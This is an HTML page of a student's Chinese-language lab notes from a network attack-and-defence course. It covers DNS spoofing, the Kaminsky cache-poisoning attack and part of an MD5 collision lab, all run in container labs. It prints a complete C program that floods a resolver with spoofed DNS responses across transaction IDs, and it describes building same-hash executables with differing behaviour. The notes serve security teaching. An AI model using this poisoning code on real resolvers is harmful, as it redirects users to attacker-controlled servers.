@@ -1,0 +1,956 @@
+<!doctype html><html lang="zh-CN"><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1"><meta name="description" content="网络攻防技术课程实验笔记：DNS 欺骗、MD5 碰撞、TCP 攻击、Vulnhub 靶场、XSS、幽灵攻击与缓冲区溢出。"><title>网络攻防实验笔记 · Akun</title><style>*{box-sizing:border-box}html{scroll-behavior:smooth}body{margin:0;background:#f4f8f7;color:#294043;font:16px/1.95 system-ui,"Microsoft YaHei",sans-serif}header{background:#fff;border-bottom:1px solid #e2ecea;padding:18px 24px}header div{max-width:1100px;margin:auto;display:flex;justify-content:space-between;gap:16px}a{color:#287e80;text-decoration:none}a:hover{text-decoration:underline}.brand{font-weight:700;color:#294043}.layout{max-width:1120px;margin:48px auto 80px;padding:0 20px;display:grid;grid-template-columns:200px minmax(0,1fr);gap:30px;align-items:start}.toc{position:sticky;top:24px;max-height:85vh;overflow:auto;color:#6b8282;font-size:14px}.toc strong{color:#315657;margin-bottom:12px}.toc>a:not(.sub){font-weight:700;margin-top:8px}.toc strong,.toc a{display:block}.toc a{padding:4px 0}.toc a.sub{padding-left:12px;font-size:13px;color:#738789}.paper{background:#fff;border:1px solid #e1ebe9;padding:clamp(28px,5vw,58px);box-shadow:0 12px 40px #193f3510;min-width:0}.eyebrow{color:#287e80;font-weight:700;font-size:13px;letter-spacing:.12em}h1{font-size:clamp(30px,5vw,43px);line-height:1.35;margin:16px 0}.lead{color:#607779;font-size:17px}.paper h2{font-size:26px;margin:2.2em 0 .8em;padding-bottom:.5em;border-bottom:1px solid #e3edeb;scroll-margin-top:20px}.paper section:first-of-type h2{margin-top:1.2em}.paper h3{font-size:20px;color:#315f60;margin:1.8em 0 .6em;scroll-margin-top:20px}.paper h4{font-size:16.5px;color:#2f5d5e;margin:1.6em 0 .5em;scroll-margin-top:20px}.paper p{color:#415b5e;margin:.6em 0}.paper ul{color:#415b5e;margin:.6em 0 .8em 1.5em;padding:0}.paper li{margin:.25em 0}.paper img{display:block;max-width:100%;height:auto;margin:0 auto;border:1px solid #e1ebe9;border-radius:5px}figure{margin:20px 0 26px}pre{background:#f2f7f6;border:1px solid #e1ebe9;border-left:3px solid #5fa59e;border-radius:4px;padding:14px 16px;overflow-x:auto;font:13px/1.65 Consolas,"Courier New",monospace;color:#2d4a4d;margin:14px 0 22px}footer{text-align:center;color:#778b8a;padding:0 20px 35px;font-size:13px}@media(max-width:720px){.layout{display:block;margin:22px auto 50px}.toc{position:static;max-height:none;background:#eaf3f1;padding:14px 16px;margin-bottom:18px;border-radius:6px}.paper{padding:26px 22px}}</style></head><body><header><div><a class="brand" href="/">Akun 的主页</a><a href="/#notes">返回学习笔记</a></div></header><div class="layout"><nav class="toc" aria-label="笔记目录"><strong>本文目录</strong><a href="#lab-dns">一、DNS 欺骗实验</a><a class="sub" href="#dns-task">作业题目</a><a class="sub" href="#dns-steps">实验步骤及结果</a><a href="#lab-md5">二、MD5 碰撞实验</a><a class="sub" href="#md5-task">作业题目</a><a class="sub" href="#md5-steps">实验步骤及结果</a><a class="sub" href="#md5-summary">实验总结</a><a href="#lab-tcp">三、TCP 攻击实验</a><a class="sub" href="#tcp-task">作业题目</a><a class="sub" href="#tcp-steps">实验步骤及结果</a><a href="#lab-breach">四、Vulnhub 实战靶场 Breach 1.0</a><a class="sub" href="#breach-task">作业题目</a><a class="sub" href="#breach-steps">实验步骤及结果</a><a href="#lab-xss">五、XSS 攻击实验</a><a class="sub" href="#xss-task">作业题目</a><a class="sub" href="#xss-steps">实验步骤及结果</a><a href="#lab-spectre">六、幽灵攻击实验</a><a class="sub" href="#spectre-task">作业题目</a><a class="sub" href="#spectre-steps">实验步骤及结果</a><a href="#lab-bof">七、缓冲区溢出实验</a><a class="sub" href="#bof-task">作业题目</a><a class="sub" href="#bof-steps">实验步骤及结果</a><a class="sub" href="#bof-summary">实验总结</a></nav><main class="paper">
+<div class="eyebrow">学习笔记 / 网络攻防</div>
+<h1>网络攻防实验笔记</h1>
+<p class="lead">网络攻防技术课程实践报告合集，按课程目录顺序整理 7 个实验：从协议层攻击（DNS、TCP）到漏洞利用（缓冲区溢出、幽灵攻击、XSS、MD5 碰撞）与综合靶场实战。</p>
+<section id="lab-dns"><h2>一、DNS 欺骗实验</h2>
+<h3 id="dns-task">1 作业题目</h3>
+<p>本实验的目标是让学生获得对DNS（域名系统）的各种攻击的第一手经验。DNS 是互联网的电话簿；它将主机名转换为IP 地址，反之亦然。这种转换是通过DNS 解析实现的，这种解析发生在幕后。DNS欺骗攻击以各种方式操纵此解析过程，目的是将用户误导到其他目的地，这些目的地通常是恶意的。本实验室主要研究几种DNS 欺骗攻击技术。学生将首先设置和配置DNS 服务器，然后在实验室环境中的目标上尝试各种DNS 欺骗攻击。</p>
+<p>第一个大实验任务（本地DNS 欺骗）中进行的攻击假设攻击者位于同一本地网络上，因此可以嗅探DNS 数据包。这个假设是为了简化实验任务。第二个大实验任务为远程DNS 攻击实验，攻击者在没有嗅探数据包的情况下发起远程欺骗攻击，远程攻击实验室比本地DNS 欺骗实验更具挑战性。</p>
+<h3 id="dns-steps">2 实验步骤及结果</h3>
+<h4>Local DNS Attack Lab</h4>
+<h4>实验准备：</h4>
+<figure><img src="/assets/netsec/dns-001.jpg" alt="DNS 欺骗实验 实验截图" loading="lazy"></figure>
+<figure><img src="/assets/netsec/dns-002.jpg" alt="DNS 欺骗实验 实验截图" loading="lazy"></figure>
+<p>成功启动所有的虚拟容器环境。</p>
+<h4>Task1: 直接欺骗用户回应</h4>
+<p>任务分析：参考示例代码，编写一个程序实现，嗅探用户发送给本地DNS 服务器的DNS 请求，嗅探到后立即伪造DNS 响应数据包，在真实的响应到达用户前，将伪造的虚假DNS 响应包发送回用户，造成DNS 攻击。（针对Local DNS Server 响应DNS 请求进行攻击）</p>
+<p>（1）先使用ifconfig 命令查看对应的10.9.0.0/24 对应的网卡：</p>
+<figure><img src="/assets/netsec/dns-003.jpg" alt="DNS 欺骗实验 实验截图" loading="lazy"></figure>
+<p>（2）按照题目给的框架编写代码Direct_Spoofing.py:</p>
+<figure><img src="/assets/netsec/dns-004.jpg" alt="DNS 欺骗实验 实验截图" loading="lazy"></figure>
+<p>（3）在Attacker 中运行Direct_Spoofing.py，然后在user 中执行命令dig www.example.com：</p>
+<figure><img src="/assets/netsec/dns-005.jpg" alt="DNS 欺骗实验 实验截图" loading="lazy"></figure>
+<figure><img src="/assets/netsec/dns-006.jpg" alt="DNS 欺骗实验 实验截图" loading="lazy"></figure>
+<p>可以看到接收到的IP 地址为1.2.3.4，说明成功使用户接收到我们伪造的DNS 响应数据包，使用户定向到攻击者的服务器。</p>
+<h4>Task2: DNS 缓存投毒攻击——伪造响应</h4>
+<p>实验分析：修改代码实现DNS 投毒攻击：模拟其他DNS 服务器，给Local DNS Server 响应虚假IP，使该虚假内容会在Local DNS Server 中保留一段时间，达到伪造一次但能长时间保持影响直到下一次缓存更新。（针对Local DNS Server Cache 进行攻击）。</p>
+<p>（1）先进入Local DNS Server 容器，清空缓存：</p>
+<figure><img src="/assets/netsec/dns-007.jpg" alt="DNS 欺骗实验 实验截图" loading="lazy"></figure>
+<p>（2）编写程序Posion.py 实现DNS 投毒攻击：</p>
+<figure><img src="/assets/netsec/dns-008.jpg" alt="DNS 欺骗实验 实验截图" loading="lazy"></figure>
+<p>在上一个任务的Direct_Spoofing.py 上修改filter 为Local_DNS_server 的IP，即10.9.0.53。</p>
+<p>（3）在Attacker 中运行Posion.py，在user 中执行dig www.example.com：</p>
+<figure><img src="/assets/netsec/dns-009.jpg" alt="DNS 欺骗实验 实验截图" loading="lazy"></figure>
+<figure><img src="/assets/netsec/dns-010.jpg" alt="DNS 欺骗实验 实验截图" loading="lazy"></figure>
+<p>可以看到成功让用户接收到我们伪造的DNS 响应数据包。</p>
+<p>（4）打印Local_DNS_Server 的本地缓存：</p>
+<figure><img src="/assets/netsec/dns-011.jpg" alt="DNS 欺骗实验 实验截图" loading="lazy"></figure>
+<figure><img src="/assets/netsec/dns-012.jpg" alt="DNS 欺骗实验 实验截图" loading="lazy"></figure>
+<p>可以看到成功改变Local_DNS_Cache，实现了DNS 投毒攻击。</p>
+<h4>Task3: 欺骗NS 记录</h4>
+<p>实验分析：编写程序扩大DNS 污染的影响范围，使本地DNS 服务器将攻击者控制的域名服务器（例如ns.attacker32.com）作为example.com 域的权威域名服务器进行缓存，使得用户以后对example.com 域内任何主机名的查询都将被发送到攻击者控制的域名服务器。</p>
+<p>（1）首先清空Local_DNS_Server 的缓存，并编写程序NS_Spoof.py：</p>
+<figure><img src="/assets/netsec/dns-013.jpg" alt="DNS 欺骗实验 实验截图" loading="lazy"></figure>
+<p>（2）还是在Attacker 上运行NS_Spoof.py，在user 上执行dig example.com命令dig austin.example.com 命令：</p>
+<figure><img src="/assets/netsec/dns-014.jpg" alt="DNS 欺骗实验 实验截图" loading="lazy"></figure>
+<figure><img src="/assets/netsec/dns-015.jpg" alt="DNS 欺骗实验 实验截图" loading="lazy"></figure>
+<figure><img src="/assets/netsec/dns-016.jpg" alt="DNS 欺骗实验 实验截图" loading="lazy"></figure>
+<figure><img src="/assets/netsec/dns-017.jpg" alt="DNS 欺骗实验 实验截图" loading="lazy"></figure>
+<p>可以看到均指向我们伪造的虚假IP，说明攻击成功。</p>
+<figure><img src="/assets/netsec/dns-018.jpg" alt="DNS 欺骗实验 实验截图" loading="lazy"></figure>
+<p>而之所以返回的IP 不一样，是因为由上图可以看到，在Attacker 容器中的/etc/bind/zone_example.com 文件，发现在指向ns.attacker32.com 的域名的解析方式如图所示。</p>
+<p>（3）进入Local_DNS_Server 查看本地缓存：</p>
+<figure><img src="/assets/netsec/dns-019.jpg" alt="DNS 欺骗实验 实验截图" loading="lazy"></figure>
+<p>可以看到authauthority 被修改成我们伪造的样子，再次证明攻击成功。</p>
+<h4>Task4: 伪造另一域名的NS 记录</h4>
+<p>实验分析：本任务需要编写程序在Authority 部分添加额外的条目，让ns.attacker32.com 也被用作google.com 的名称服务器。</p>
+<p>（1）编写程序NS_Spoof.py:</p>
+<figure><img src="/assets/netsec/dns-020.jpg" alt="DNS 欺骗实验 实验截图" loading="lazy"></figure>
+<p>（2）在Attacker 中运行NS_spoof.py，在user 中执行dig www.example.com，然后再次查看本地DNS 的缓存：</p>
+<figure><img src="/assets/netsec/dns-021.jpg" alt="DNS 欺骗实验 实验截图" loading="lazy"></figure>
+<figure><img src="/assets/netsec/dns-022.jpg" alt="DNS 欺骗实验 实验截图" loading="lazy"></figure>
+<figure><img src="/assets/netsec/dns-023.jpg" alt="DNS 欺骗实验 实验截图" loading="lazy"></figure>
+<p>可以看到篡改成功，说明攻击成功。</p>
+<h4>Task5: 附加部分中的欺骗记录</h4>
+<p>实验分析：编写程序伪造一个DNS 响应包，能够对Local DNS Server 的本地缓存中的AUTHORITY SECTION 和ADDITIONAL SECTION 进行修改：在AUTHORITY SECTION中，添加两个NS记录让example.com 指向ns.attacker32.com 和ns.example.com；在ADDITIONAL SECTION 中，提供相关的A 记录，包括ns.attacker32.com、ns.example.net 和www.facebook.com的IP 地址。过程中观察伪造的DNS 响应包如何被BIND 9 DNS 服务器处理，并分析哪些条目会被成功缓存，哪些不会，特别是对ADDITIONAL SECTION 中的条目的缓存行为进行分析。</p>
+<p>（1）先清空Local_DNS_Server 的本地缓存并编写程序Task5.py:</p>
+<figure><img src="/assets/netsec/dns-024.jpg" alt="DNS 欺骗实验 实验截图" loading="lazy"></figure>
+<p>（2）在Attacker 中运行Task5.py，并在user 中执行dig www.example.ccom后，查看本地DNS 的缓存：</p>
+<figure><img src="/assets/netsec/dns-025.jpg" alt="DNS 欺骗实验 实验截图" loading="lazy"></figure>
+<p>可以看到两条NS 记录全部录入，而additional 的三条记录只录入了一条。</p>
+<p>而另外两条记录被丢弃，是因为当DNS 服务器收到一个查询请求时，它通常只会关注与请求的域相关的记录，并且会忽略超出域的附加记录。这意味着超出域的附加记录不会被处理，也不会返回给查询的客户端。所以www.facebook.com被丢弃了。另外对于ns.example.net，因为5.6.7.8 是一个无法连接的服务器，所以被丢弃。</p>
+<h4>The Kaminsky Attack Lab</h4>
+<p>实验分析：</p>
+<p>1.Kaminsky Attack（卡明斯基攻击）是一种针对DNS（Domain Name System）服务器的缓存中毒攻击（DNS Cache Poisoning）。这种攻击于2008年由安全研究员丹·卡明斯基（Dan Kaminsky）发现，并且具有高效性和隐蔽性，影响范围广泛。</p>
+<p>2.DNS 缓存的工作原理：DNS 服务器通过递归查询的方式解析域名。为了提高效率，DNS 服务器会缓存查询结果并将其提供给其他请求者。例如，当一个用户请求解析example.com 时，DNS 服务器会将解析结果缓存一段时间。</p>
+<p>3.DNS 缓存中毒的目标：攻击者通过伪造的DNS 响应，向目标DNS 服务器注入恶意的解析记录。如果成功，用户请求合法域名（如example.com）时，DNS 服务器会提供错误的记录（如将example.com 指向攻击者的IP 地址）。</p>
+<p>4.关键要素：DNS 请求包含了一个16 位的事务ID（Transaction ID, TXID），用于匹配请求和响应。缓存中毒需要满足以下条件：</p>
+<p>（1）响应必须在合法的DNS 服务器答复之前到达。</p>
+<p>（2）响应的事务ID 必须与请求匹配。</p>
+<p>（3）域名查询必须正确（例如example.com 的问题部分匹配）。</p>
+<p>（4）传统缓存中毒攻击的问题：由于事务ID 仅有16 位，可能的值只有65,536 种。在传统攻击中，攻击者需要猜测事务ID 并伪造响应。如果事务ID 不匹配，则响应会被丢弃。</p>
+<p>5.Kaminsky 攻击：卡明斯基发现了一种高效的方式，通过利用DNS 的递归查询特性，使缓存中毒攻击变得更容易。Kaminsky 攻击过程：</p>
+<p>5.1 触发DNS 递归查询：攻击者向受害DNS 服务器发送一个针对不存在子域的请求，例如random1234.example.com。因为该子域不存在，目标DNS 服务器会向权威DNS 服务器查询。</p>
+<p>5.2 伪造响应：攻击者伪造来自权威DNS 服务器的响应，尝试注入错误的A 记录（IPv4 地址）。例如，将example.com 的A 记录替换为攻击者的IP 地址。</p>
+<p>5.3 重复尝试：攻击者通过快速发送大量伪造响应来覆盖所有可能的事务ID 值。如果事务ID 匹配且响应先到达，则恶意数据被缓存。</p>
+<h4>Task1: 实验环境准备</h4>
+<p>（1）启动容器环境：</p>
+<figure><img src="/assets/netsec/dns-026.jpg" alt="DNS 欺骗实验 实验截图" loading="lazy"></figure>
+<figure><img src="/assets/netsec/dns-027.jpg" alt="DNS 欺骗实验 实验截图" loading="lazy"></figure>
+<figure><img src="/assets/netsec/dns-028.jpg" alt="DNS 欺骗实验 实验截图" loading="lazy"></figure>
+<p>可以看到，容器环境成功启动。</p>
+<p>（2）在user 容器中输入dig www.example.com 查看查询结果：</p>
+<figure><img src="/assets/netsec/dns-029.jpg" alt="DNS 欺骗实验 实验截图" loading="lazy"></figure>
+<p>可以看到在ANSWER SECTION 中可以看到结果。</p>
+<p>（3）在user 容器中输入dig @ns.attacker32.com www.example.com 并查看查询结果：</p>
+<figure><img src="/assets/netsec/dns-030.jpg" alt="DNS 欺骗实验 实验截图" loading="lazy"></figure>
+<p>可以看到成功得到查询结果。</p>
+<h4>Task2: 构造DNS 请求</h4>
+<p>实验分析：该任务是要伪造DNS 请求给Local_DNS_Server，使其向example.com 发送DNS 查询。</p>
+<p>（1）撰写伪造发送程序task2.py：</p>
+<figure><img src="/assets/netsec/dns-031.jpg" alt="DNS 欺骗实验 实验截图" loading="lazy"></figure>
+<p>将请求域名写为austin.example.com，目的地址设置为10.9.0.53，目的端口为53。</p>
+<p>（2）使用wireshark 监听Local_DNS_server,并运行task2.py：</p>
+<figure><img src="/assets/netsec/dns-032.jpg" alt="DNS 欺骗实验 实验截图" loading="lazy"></figure>
+<p>可以看到Local_DNS_Server 接收到伪造的DNS 请求后，会向外发送DNS 请求，证明我们的伪造成功。</p>
+<h4>Task3: 欺骗DNS 应答</h4>
+<p>实验分析：该任务是要伪造DNS 响应数据包，并发送到Local_DNS_Server上。</p>
+<p>（1）编写task3.py 程序：</p>
+<figure><img src="/assets/netsec/dns-033.jpg" alt="DNS 欺骗实验 实验截图" loading="lazy"></figure>
+<p>根据上一个实验，我们知道example.com的服务器的IP地址为199.43.135.53，将domain 设为example.com，并且dst 为10.9.0.53，src 为199.43.135.53.</p>
+<p>（2）使用wireshark 监听Local_DNS_Server，并运行task3.py：</p>
+<figure><img src="/assets/netsec/dns-034.jpg" alt="DNS 欺骗实验 实验截图" loading="lazy"></figure>
+<p>可以看到Local_DNS_Server 接收到伪造的DNS 响应。</p>
+<h4>Task4: 发起卡明斯基攻击</h4>
+<p>实验分析：该任务是要实现完整的卡明斯基攻击，我们如果使用.py 文件来实现伪造并发送大量的响应包，可能会因为.py 文件较低的运行速度而无法在真实的.example.com 的DNS 服务器响应返回之前将大量的伪造响应发送至Local DNS Server 上。所以此处我们编写.c 文件，利用.c 文件高效的运行速度来实现伪造数据包的发送功能。同时，考虑到使用C 语言创建伪造DNS 数据包的步骤较繁琐，所以我们使用.py 文件来简化数据包的创建过程。所以最终的Kaminsky Attack 的实现方案为.py + .c :</p>
+<p>gen_dns_request.py：伪造DNS 请求包gen_dns_response.py：伪造DNS 响应包attack.c：修改.py 伪造的DNS 数据包，并实现数据包的发送。</p>
+<p>（1）编写gen_dns_request.py 文件：</p>
+<figure><img src="/assets/netsec/dns-035.jpg" alt="DNS 欺骗实验 实验截图" loading="lazy"></figure>
+<p>将srcIP 设为10.0.0.5，而dstIP 依然是10.9.0.53。</p>
+<p>（2）编写gen_dns_response.py 文件：</p>
+<figure><img src="/assets/netsec/dns-036.jpg" alt="DNS 欺骗实验 实验截图" loading="lazy"></figure>
+<p>将dst 设为10.9.0.53，而将src 设为199.43.133.53。</p>
+<p>（3）编写attack.c 文件：</p>
+<h4>attack.c</h4>
+<pre>#include &lt;stdlib.h&gt;
+#include &lt;arpa/inet.h&gt;
+#include &lt;string.h&gt;
+#include &lt;stdio.h&gt;
+#include &lt;unistd.h&gt;
+#include &lt;time.h&gt;
+#define MAX_FILE_SIZE 1000000
+#define QNAME_OFFSET 41
+#define ANS_NAME_OFFSET 64
+#define TRANS_ID_OFFSET 28
+/* IP Header */
+struct ipheader {
+unsigned char iph_ihl:4, //IP header length
+iph_ver:4; //IP version
+unsigned char iph_tos; //Type of service
+unsigned short int iph_len; //IP Packet length (data + header)
+unsigned short int iph_ident; //Identification
+unsigned short int iph_flag:3, //Fragmentation flags
+iph_offset:13; //Flags offset
+unsigned char iph_ttl; //Time to Live
+unsigned char iph_protocol; //Protocol type
+unsigned short int iph_chksum; //IP datagram checksum
+struct in_addr iph_sourceip; //Source IP address
+struct in_addr iph_destip;//Destination IP address
+};
+void send_dns_request(unsigned char *pkt, int pktsize, char* name);
+void send_dns_response(unsigned char* pkt, int pktsize, char* name, unsigned short id);
+void send_raw_packet(char * buffer, int pkt_size);
+int main()
+{
+srand(time(NULL));
+// Load the DNS request packet from file
+FILE * f_req = fopen("ip_req.bin", "rb");
+if (!f_req) {
+perror("Can't open 'ip_req.bin'");
+exit(1);
+}
+unsigned char ip_req[MAX_FILE_SIZE];
+int n_req = fread(ip_req, 1, MAX_FILE_SIZE, f_req);
+// Load the first DNS response packet from file
+FILE * f_resp = fopen("ip_resp.bin", "rb");
+if (!f_resp) {
+perror("Can't open 'ip_resp.bin'");
+exit(1);
+}
+unsigned char ip_resp[MAX_FILE_SIZE];
+int n_resp = fread(ip_resp, 1, MAX_FILE_SIZE, f_resp);
+char a[26]="abcdefghijklmnopqrstuvwxyz";
+unsigned short trans_id = 0;
+while (1) {
+// Generate a random name with length 5
+char name[6];
+name[5]='\0'; // Null-terminate the string
+for (int k=0; k&lt;5; k++)
+name[k] = a[rand() % 26];
+printf("Sending DNS request for name: %s\n", name); // Print the name
+/* Step 1. Send a DNS request to the targeted local DNS server.
+This will trigger the DNS server to send out DNS queries */
+send_dns_request(ip_req, n_req, name);
+/* Step 2. Send many spoofed responses to the targeted local DNS server,
+each one with a different transaction ID. */
+for (int i = 0; i&lt; 500; i++){
+send_dns_response(ip_resp, n_resp, name, trans_id);
+trans_id++;
+}
+}
+}
+void send_dns_request(unsigned char *pkt, int pktsize, char* name)
+{
+// Use for sending DNS request.
+// Step 1: replace qname with name, at offset 41
+memcpy(pkt+QNAME_OFFSET, name, 5);
+// Step 2: send the dns query out
+send_raw_packet(pkt, pktsize);
+}
+void send_dns_response(unsigned char* pkt, int pktsize, char* name, unsigned short id)
+{
+//Use for sending forged DNS response.
+// the C code will modify src, qname, rrname and the id field
+// Step 1: Modify the name in the question field (offset=41)
+memcpy(pkt+QNAME_OFFSET, name, 5);
+// Step 2: Modify the name in the answer field (offset=64)
+memcpy(pkt+ANS_NAME_OFFSET, name, 5);
+// Step 3: Modify the transaction ID field (offset=28)
+unsigned short net_id = htons(id);// htons converts to network byte order
+memcpy(pkt+TRANS_ID_OFFSET, &amp;net_id, 2);
+//Step 4: send the dns response out
+send_raw_packet((char*)pkt, pktsize);
+}
+/* Send the raw packet out
+*buffer: to contain the entire IP packet, with everything filled out.
+*pkt_size: the size of the buffer.
+* */
+void send_raw_packet(char * buffer, int pkt_size)
+{
+struct sockaddr_in dest_info;
+int enable = 1;
+// Step 1: Create a raw network socket.
+int sock = socket(AF_INET, SOCK_RAW, IPPROTO_RAW);
+// Step 2: Set socket option.
+setsockopt(sock, IPPROTO_IP, IP_HDRINCL,
+&amp;enable, sizeof(enable));
+// Step 3: Provide needed information about destination.
+struct ipheader *ip = (struct ipheader *) buffer;
+dest_info.sin_family = AF_INET;
+dest_info.sin_addr = ip-&gt;iph_destip;
+// Step 4: Send the packet out.
+sendto(sock, buffer, pkt_size, 0,
+(struct sockaddr *)&amp;dest_info, sizeof(dest_info));
+close(sock);
+}</pre>
+<p>（4）在Attacker 中先后运行gen_dns_request.py, gen_dns_response.py, attack.c文件：</p>
+<figure><img src="/assets/netsec/dns-037.jpg" alt="DNS 欺骗实验 实验截图" loading="lazy"></figure>
+<figure><img src="/assets/netsec/dns-038.jpg" alt="DNS 欺骗实验 实验截图" loading="lazy"></figure>
+<figure><img src="/assets/netsec/dns-039.jpg" alt="DNS 欺骗实验 实验截图" loading="lazy"></figure>
+<p>（5）进入Local_DNS_Server 容器后查看本地缓存：</p>
+<figure><img src="/assets/netsec/dns-040.jpg" alt="DNS 欺骗实验 实验截图" loading="lazy"></figure>
+<figure><img src="/assets/netsec/dns-041.jpg" alt="DNS 欺骗实验 实验截图" loading="lazy"></figure>
+<p>可以看到，本地缓存已经成功存入ns.attacker32.com,说明攻击成功。</p>
+<h4>Task5: 任务结果验证</h4>
+<p>实验分析：该实验是要测试Task4 的攻击与否，输入dig www.example.com后的结果应该与dig @ns.attacker32.com www.example.com 的结果相同。</p>
+<p>（1）输入dig www.example.com 查看结果：</p>
+<figure><img src="/assets/netsec/dns-042.jpg" alt="DNS 欺骗实验 实验截图" loading="lazy"></figure>
+<p>（2）输入dig @ns.attacker32.com www.example.com 查看结果：</p>
+<figure><img src="/assets/netsec/dns-043.jpg" alt="DNS 欺骗实验 实验截图" loading="lazy"></figure>
+<p>可以看到两者的结果相同，证明我们的攻击成功。</p>
+</section>
+<section id="lab-md5"><h2>二、MD5 碰撞实验</h2>
+<h3 id="md5-task">1 作业题目</h3>
+<p>本次实验主要是加深大家对MD5 碰撞及其原理的理解，使用SEED实验环境中的工具及编程语言，完成以下任务：</p>
+<p>a) 使用md5collgen 生成两个MD5 值相同的文件，并利用bless 十六进制编辑器查看输出的两个文件，描述你观察到的情况；</p>
+<p>b) 参考Lab3_task2.c 的代码，生成两个MD5 值相同但输出不同的两个可执行文件。</p>
+<p>c) 参考Lab3_task3.c 的代码，生成两个MD5 值相同但代码行为不相同的可执行文件。</p>
+<p>d) 回答问题：通过上面的实验，请解释为什么可以做到不同行为的两个可执行文件具有相同的MD5 值？</p>
+<h3 id="md5-steps">2 实验步骤及结果</h3>
+<h4>a)使用md5collgen 生成两个MD5 值相同的文件，并利用bless</h4>
+<p>十六进制编辑器查看输出的两个文件，描述你观察到的情况</p>
+<p>（1）首先是创建前缀文件prefix.txt，然后输入内容：</p>
+<figure><img src="/assets/netsec/md5-001.jpg" alt="MD5 碰撞实验 实验截图" loading="lazy"></figure>
+<p>（2）然后使用md5collgen 工具生成两个具有相同MD5 哈希值的文件out1.bin 和out2.bin：</p>
+<figure><img src="/assets/netsec/md5-002.jpg" alt="MD5 碰撞实验 实验截图" loading="lazy"></figure>
+<p>（3）然后验证文件内容和哈希值是否相同：</p>
+<figure><img src="/assets/netsec/md5-003.jpg" alt="MD5 碰撞实验 实验截图" loading="lazy"></figure>
+<p>由结果可以看到，两个文件内容不同，但两个文件的哈希值相同。</p>
+<p>问题一：如果您的文件前缀长度不是64 的倍数，会发生什么情况？</p>
+<figure><img src="/assets/netsec/md5-004.jpg" alt="MD5 碰撞实验 实验截图" loading="lazy"></figure>
+<figure><img src="/assets/netsec/md5-005.jpg" alt="MD5 碰撞实验 实验截图" loading="lazy"></figure>
+<p>现在文件前缀的长度就不是64 的倍数，可以看到，会对前缀进行填充，补0 至64Byte。</p>
+<p>问题二：创建一个恰好64 字节的前缀文件，再次运行碰撞工具，观察会发生什么情况？</p>
+<p>将prefix.txt 中的内容改为:</p>
+<p>abcdefghijklmnopqrstuvwxyzabcdefghijklmnopqrstuvwxyzabcdefghijk，加上文件结束符0A 正好64Byte。</p>
+<figure><img src="/assets/netsec/md5-006.jpg" alt="MD5 碰撞实验 实验截图" loading="lazy"></figure>
+<p>由结果可以看出，现在没有进行补零，不需要进行额外填充。</p>
+<p>问题三：MD5 碰撞生成器生成的两个输出文件的128 字节数据是否完全不同？请识别出所有存在差异的字节。</p>
+<p>根据前面的例子可以看到，在这128 个字节中，前缀对应的字节是相同的，而碰撞数据对应的字节是不同的，这些不同的数量和位置都是不固定的。</p>
+<p>对刚刚两个md5 相同的文件分别加上一个后缀，然后再查看它们的md5：</p>
+<figure><img src="/assets/netsec/md5-007.jpg" alt="MD5 碰撞实验 实验截图" loading="lazy"></figure>
+<p>可以看到，md5 相同的文件加上相同的后缀后，md5 依然相同。</p>
+<h4>b)参考Lab3_task2.c 的代码，生成两个MD5 值相同但输出不</h4>
+<p>同的两个可执行文件。</p>
+<p>（1）先新建pro.c 文件，修改其中的内容如下：</p>
+<figure><img src="/assets/netsec/md5-008.jpg" alt="MD5 碰撞实验 实验截图" loading="lazy"></figure>
+<p>（2）进行编译后，定位到字符串存储的位置，在0x3020 位置：</p>
+<figure><img src="/assets/netsec/md5-009.jpg" alt="MD5 碰撞实验 实验截图" loading="lazy"></figure>
+<p>（3）截取到12340 位置，计算得到在12320 到12379 范围内，12352为64 的倍数，因此把12352 后面的截取出来（命令为：tail -c +12353 pro &gt;suffix）</p>
+<figure><img src="/assets/netsec/md5-010.jpg" alt="MD5 碰撞实验 实验截图" loading="lazy"></figure>
+<p>(4）然后对prefix 生成md5 相同的两个文件：</p>
+<figure><img src="/assets/netsec/md5-011.jpg" alt="MD5 碰撞实验 实验截图" loading="lazy"></figure>
+<p>（5）再将刚才的suffix 接到prefix1 和prefix2 两个文件后，并赋予执行权限：</p>
+<figure><img src="/assets/netsec/md5-012.jpg" alt="MD5 碰撞实验 实验截图" loading="lazy"></figure>
+<p>（6）进行运行查看输出结果：</p>
+<figure><img src="/assets/netsec/md5-013.jpg" alt="MD5 碰撞实验 实验截图" loading="lazy"></figure>
+<p>从结果可以看到，两个输出是不同的。</p>
+<h4>c) 参考Lab3_task3.c 的代码，生成两个MD5 值相同但代码行为</h4>
+<p>不相同的可执行文件。</p>
+<p>（1）新建origin.c 文件，并修改其中的内容如下：</p>
+<figure><img src="/assets/netsec/md5-014.jpg" alt="MD5 碰撞实验 实验截图" loading="lazy"></figure>
+<p>（2）进行编译并查找两个数组的位置：</p>
+<figure><img src="/assets/netsec/md5-015.jpg" alt="MD5 碰撞实验 实验截图" loading="lazy"></figure>
+<p>（3）与上一个task 的方法相同，构造两个md5 相同的文件：</p>
+<figure><img src="/assets/netsec/md5-016.jpg" alt="MD5 碰撞实验 实验截图" loading="lazy"></figure>
+<figure><img src="/assets/netsec/md5-017.jpg" alt="MD5 碰撞实验 实验截图" loading="lazy"></figure>
+<p>（4）截取生成的字符串，并截取第二个字符串后面的内容：</p>
+<figure><img src="/assets/netsec/md5-018.jpg" alt="MD5 碰撞实验 实验截图" loading="lazy"></figure>
+<p>（5）将碰撞数据（middle）再次追加到prefix1 和prefix2 文件末尾，同时将suffix 文件（包含恶意代码段）的内容追加到prefix1 和prefix2 文件末尾，并为文件添加可执行权限。</p>
+<figure><img src="/assets/netsec/md5-019.jpg" alt="MD5 碰撞实验 实验截图" loading="lazy"></figure>
+<p>（6）进行运行并检查md5 的值：</p>
+<figure><img src="/assets/netsec/md5-020.jpg" alt="MD5 碰撞实验 实验截图" loading="lazy"></figure>
+<p>根据结果可以看到，虽然运行了不同的代码，但是md5 的值是相同的</p>
+<h4>d)回答问题：通过上面的实验，请解释为什么可以做到不同行为</h4>
+<p>的两个可执行文件具有相同的MD5 值？</p>
+<p>(1)MD5 算法的原理与缺陷：MD5 是一种哈希算法，它将任意长度的数据映射为128 位（16 字节）的哈希值。其计算过程是通过对输入数据进行多轮的位运算和逻辑操作，逐步生成固定长度的哈希值。但MD5 存在严重的缺陷，它并非是一个完美的单向散列函数。理论上，根据鸽巢原理，由于输入数据的可能性几乎是无限的，而MD5 的哈希值空间是有限的（2^128 种可能），必然存在不同的输入数据会产生相同的哈希值，也就是碰撞。而且，随着密码学家对MD5 算法研究的深入，发现了一些可以主动构造碰撞数据的方法。</p>
